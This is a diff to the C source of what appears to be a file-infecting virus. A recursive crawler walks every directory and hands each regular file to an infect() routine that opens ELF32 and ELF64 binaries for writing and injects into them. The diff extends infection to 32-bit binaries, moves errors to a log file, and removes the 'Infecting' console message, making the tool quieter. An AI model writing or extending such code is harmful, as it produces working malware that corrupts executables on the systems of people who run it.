@@ -4,6 +4,7 @@
 #include "includes/crawler.h"
 #include "includes/lib.h"
 #include "includes/elf.h"
+#include "includes/logger.h"
 
 #include <dirent.h>
 #include <stdbool.h>
@@ -42,7 +43,7 @@ static bool	init_infect(const char *filepath, t_file *file)
 	file->stream = fopen(filepath, "r+");
 	if (!file->stream)
 	{
-		fprintf(stderr, "Error: Failed to open the file %s\n", filepath);
+		writeLog(craftLog("Failed to open the file %s", filepath), ERROR);
 		return (false);
 	}
 
@@ -65,19 +66,18 @@ void	infect(const char *filepath)
 		return;
 	switch (file.type) {
 		case FILE_ELF32:
-			printf("FILE_ELF32\n");
-			break;
 		case FILE_ELF64:
-			printf("FILE_ELF64\n");
-			file.info = calloc(1, sizeof(t_elf64));
+			file.info = calloc(1, sizeof(t_elf));
 			if (!file.info)
 			{
-				fprintf(stderr, "Error: Failed to allocated memory for t_elf64 struct\n");
+				writeLog(craftLog("Failed to allocate memory for t_elf struct"), ERROR);
 				break;
 			}
 			// We will need it later for the injection
-			(*(t_elf64 *)(file.info)).filesize = &file.filesize;
-			infectElf64(file.stream, &file);
+			(*(t_elf *)(file.info)).filesize = &file.filesize;
+			(*(t_elf *)(file.info)).bits = file.type == FILE_ELF32 ? 32u : 64u;
+			file.filepath = filepath;
+			infectElf(file.stream, &file);
 			break;
 		default:
 			printf("FILE_UNKNOWN\n");
@@ -133,7 +133,7 @@ static t_entry_type	getEntryType(const char *filepath)
  *         if there an ELF (both 32/64 bits there)
  * @return true if the function have it norrmal behiavor, false if a probleme happend
  */
-t_crawling_status	crawl(char *current_location, size_t iteration)
+void	crawl(char *current_location, size_t iteration)
 {
 	// "de" is the structure who represente the current entry on the directory.
 	// It provided information like his name, his mode (if is file, directory,
@@ -145,15 +145,13 @@ t_crawling_status	crawl(char *current_location, size_t iteration)
 	// system. He is craft with the location we are currently on and the entry
 	// we currently have
 	char				*new_location = NULL;
-	// "cr" is an enum with error code to keep a trace in case of failure on the crawler part
-	t_crawling_status	cr = CRAWLER_CONTINUE;
 
 	// Open the current directory
 	dir_ptr = opendir(current_location);
 	if (!dir_ptr)
 	{
-		fprintf(stderr, "Error: Failed to open the directory %s\n", current_location);
-		return (CRAWLER_ERROR);
+		writeLog(craftLog("Failed to open directory %s", current_location), ERROR);
+		return;
 	}
 
 	while ((de = readdir(dir_ptr)))
@@ -165,7 +163,7 @@ t_crawling_status	crawl(char *current_location, size_t iteration)
 		new_location = createNextLocation(current_location, de->d_name);
 		if (!new_location)
 		{
-			fprintf(stderr, "Error: Failed to allocated memory for %s/%s\n", current_location, de->d_name);
+			writeLog(craftLog("Failed to allocated memory for %s/%s", current_location, de->d_name), ERROR);
 			goto epilogue;
 		}
 
@@ -174,15 +172,12 @@ t_crawling_status	crawl(char *current_location, size_t iteration)
 		{
 			// If the current entry is a directory, our program will be recursivelly called
 			// the function himself to go on the directory and sesarch for file on it
-			cr = crawl(new_location, iteration + 1);
-			if (cr == CRAWLER_ERROR)
-				goto epilogue;
+			crawl(new_location, iteration + 1);
 		}
 		else if (type == ENTRY_REGULAR)
 		{
 			// If the entry is a regular file, our program will try to infect it if is
 			// and ELF or PNG file
-			printf("Infecting %s\n", new_location);
 			infect(new_location);
 		}
 		if (new_location)
@@ -199,5 +194,5 @@ t_crawling_status	crawl(char *current_location, size_t iteration)
 			free(new_location);
 			new_location = NULL;
 		}
-	return (cr);
+	return;
 }
